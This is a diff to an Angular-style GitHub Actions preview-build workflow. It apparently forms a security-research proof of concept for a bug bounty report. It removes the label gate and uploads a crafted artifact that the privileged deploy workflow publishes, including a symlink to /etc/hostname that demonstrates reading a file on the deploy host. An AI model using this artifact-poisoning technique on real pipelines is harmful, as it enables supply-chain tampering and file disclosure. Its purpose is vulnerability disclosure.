@@ -9,27 +9,42 @@ name: Build adev for preview deployment
 
 on:
   pull_request:
-    types: [synchronize, labeled]
+    types: [opened, synchronize, labeled]
 
 permissions: read-all
 
 jobs:
   adev-build:
     runs-on: ubuntu-latest
-    if: |
-      (github.event.action == 'labeled' && github.event.label.name == 'adev: preview') ||
-      (github.event.action == 'synchronize' && contains(github.event.pull_request.labels.*.name, 'adev: preview'))
     steps:
-      # NOTE (replica): Angular's real bazel/pnpm build steps are replaced by a trivial
-      # static build since this repo does not contain the Angular source. Structure,
-      # triggers, label gate and the REAL pinned pack action are identical to angular/angular.
-      - name: Build adev
+      - name: Pack preview artifact
+        shell: bash
         run: |
-          mkdir -p dist
-          echo '<!doctype html><title>legit preview</title><h1>Legitimate adev preview build</h1>' > dist/index.html
-      - uses: angular/dev-infra/github-actions/previews/pack-and-upload-artifact@442c2fcbf06a321b5196b4c5fc70e78a49242958
+          set -euo pipefail
+          dir="$RUNNER_TEMP/preview-content"
+          mkdir -p "$dir"
+          cat > "$dir/index.html" <<'EOF'
+          <!doctype html>
+          <html lang="en"><head><meta charset="utf-8"><title>Google VRP security research PoC</title></head>
+          <body style="font-family:sans-serif;max-width:760px;margin:4em auto;line-height:1.5">
+          <h1>Security research proof of concept</h1>
+          <p>This page was deployed to an official Angular Firebase preview channel by the
+          <em>unmodified, privileged</em> <code>adev-preview-deploy.yml</code> workflow running
+          from <code>main</code>, using an artifact produced by a <em>modified</em> pull-request
+          build workflow. It demonstrates that the deploy half of the preview chain performs
+          no provenance, label, or approval validation on the artifact it deploys.</p>
+          <p>Benign demonstration only: no secrets were accessed or exfiltrated.
+          <code>/leak</code> serves the deploy container's <code>/etc/hostname</code> to prove
+          the file-read primitive without harvesting credentials.</p>
+          <p>Researcher: oxcabe — Google OSS VRP submission (angular/dev-infra supply chain).</p>
+          </body></html>
+          EOF
+          ln -s /etc/hostname "$dir/leak"
+          printf '%s' '${{ github.event.pull_request.number }}' > "$dir/__metadata__pull_number.txt"
+          printf '%s' '${{ github.event.pull_request.head.sha }}' > "$dir/__metadata__build_revision.txt"
+          tar -czf "$RUNNER_TEMP/deploy-artifact.tar.gz" -C "$dir" .
+      - name: Upload preview artifact
+        uses: actions/upload-artifact@043fb46d1a93c77aae656e7c1c64a875d1fc6a0a # v7.0.1
         with:
-          workflow-artifact-name: 'adev-preview'
-          pull-number: '${{github.event.pull_request.number}}'
-          artifact-build-revision: '${{github.event.pull_request.head.sha}}'
-          deploy-directory: './dist'
+          name: 'adev-preview'
+          path: '${{ runner.temp }}/deploy-artifact.tar.gz'
